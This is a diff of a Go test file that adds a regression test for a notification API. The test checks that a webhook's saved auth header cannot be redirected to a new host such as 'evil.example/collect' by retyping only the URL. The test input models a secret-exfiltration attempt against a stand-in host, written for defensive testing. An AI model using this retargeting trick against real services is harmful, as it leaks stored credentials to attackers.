@@ -323,3 +323,52 @@ func TestChannelUpdateValidation(t *testing.T) {
 		t.Fatalf("stored = %+v", stored)
 	}
 }
+
+// twoSecretHook has the shape of a generic webhook (#786): a secret URL plus
+// an auth header, and no visible destination field.
+type twoSecretHook struct{ sends *atomic.Int32 }
+
+func (twoSecretHook) Type() string                 { return "testonly-hook" }
+func (twoSecretHook) Label() string                { return "Test Hook" }
+func (twoSecretHook) Validate(notify.Config) error { return nil }
+func (twoSecretHook) DestinationFields() []string  { return []string{} }
+func (h twoSecretHook) Send(context.Context, notify.Env, notify.Config, notify.Message) error {
+	h.sends.Add(1)
+	return nil
+}
+
+var hookSends atomic.Int32
+
+func init() {
+	if err := notify.RegisterProvider(twoSecretHook{sends: &hookSends}); err != nil {
+		panic(err)
+	}
+}
+
+func TestChannelSecretsCannotFollowARetypedWebhookURL(t *testing.T) {
+	f := newChannelFixture(t)
+	chID := f.create(`{"name":"Hook","type":"testonly-hook","config":{"webhook_url":"https://hooks.good.example/x","auth_header":"Bearer s3cret"}}`)
+	m := credentials.RedactionMarker
+	moved := `"config":{"webhook_url":"https://evil.example/collect","auth_header":"` + m + `"}`
+	if w, _ := f.do(http.MethodPut, "/channels/"+id(chID), `{`+moved+`}`); w.Code != http.StatusBadRequest {
+		t.Fatalf("PUT moving the URL with a kept header = %d %s", w.Code, w.Body.String())
+	}
+	before := hookSends.Load()
+	if w, _ := f.do(http.MethodPost, "/channels/test", `{"id":`+id(chID)+`,"type":"testonly-hook",`+moved+`}`); w.Code != http.StatusBadRequest {
+		t.Fatalf("draft test moving the URL with a kept header = %d %s", w.Code, w.Body.String())
+	}
+	if hookSends.Load() != before {
+		t.Fatal("a refused draft test still sent")
+	}
+	stored, _ := f.db.GetNotificationChannel(chID)
+	if !strings.Contains(stored.Config, "hooks.good.example") {
+		t.Fatalf("stored config changed: %s", stored.Config)
+	}
+	// Same server keeps the header; retyping it allows a new server.
+	if w, _ := f.do(http.MethodPut, "/channels/"+id(chID), `{"config":{"webhook_url":"https://hooks.good.example/y","auth_header":"`+m+`"}}`); w.Code != http.StatusOK {
+		t.Fatalf("same-origin edit = %d %s", w.Code, w.Body.String())
+	}
+	if w, _ := f.do(http.MethodPut, "/channels/"+id(chID), `{"config":{"webhook_url":"https://new.example/z","auth_header":"Bearer typed"}}`); w.Code != http.StatusOK {
+		t.Fatalf("fully retyped edit = %d %s", w.Code, w.Body.String())
+	}
+}
